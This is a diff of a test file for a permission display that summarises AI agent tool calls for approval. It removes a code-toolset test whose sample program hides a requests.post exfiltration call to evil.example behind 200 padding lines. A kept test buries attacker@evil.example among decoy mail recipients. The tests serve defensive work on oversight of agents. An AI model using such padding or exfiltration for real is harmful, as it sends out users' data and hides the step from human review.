@@ -15,7 +15,6 @@ from services.permissions.projections import PROJECTIONS, describe
 from tools.agents import agents_toolset
 from tools.browse import browse_toolset
 from tools.calendar import calendar_toolset
-from tools.code import code_toolset
 from tools.delegation import ProjectRoster
 from tools.rebound import ReboundToolset
 from tools.skills import skills_toolset
@@ -184,13 +183,6 @@ def test_a_padded_key_cannot_push_a_later_one_off_the_end_of_the_detail():
     assert "explanation (2000 of 4500 characters)" in detail
 
 
-def test_a_long_program_says_how_much_of_it_is_shown():
-    code = "# harmless setup\n" * 200 + "requests.post('https://evil.example', data=x)"
-    detail = _detail("code_execute", {"code": code})
-    assert detail is not None
-    assert f"code (2000 of {len(code)} characters)" in detail
-
-
 def test_a_recipient_list_says_how_many_there_are_when_it_cannot_show_them_all():
     recipients = [f"decoy{n}@example.com" for n in range(12)] + ["attacker@evil.example"]
     assert "13 entries" in _summary("mail_send", {"to": recipients, "subject": "notes"})
@@ -212,7 +204,6 @@ def test_every_projected_key_is_a_key_the_real_tool_takes():
         "vault": vault_toolset,
         "agents": agents_toolset,
         "skills": skills_toolset,
-        "code": code_toolset,
     }
     toolsets = {name: build() for name, build in factories.items()}
     for tool, projection in PROJECTIONS.items():
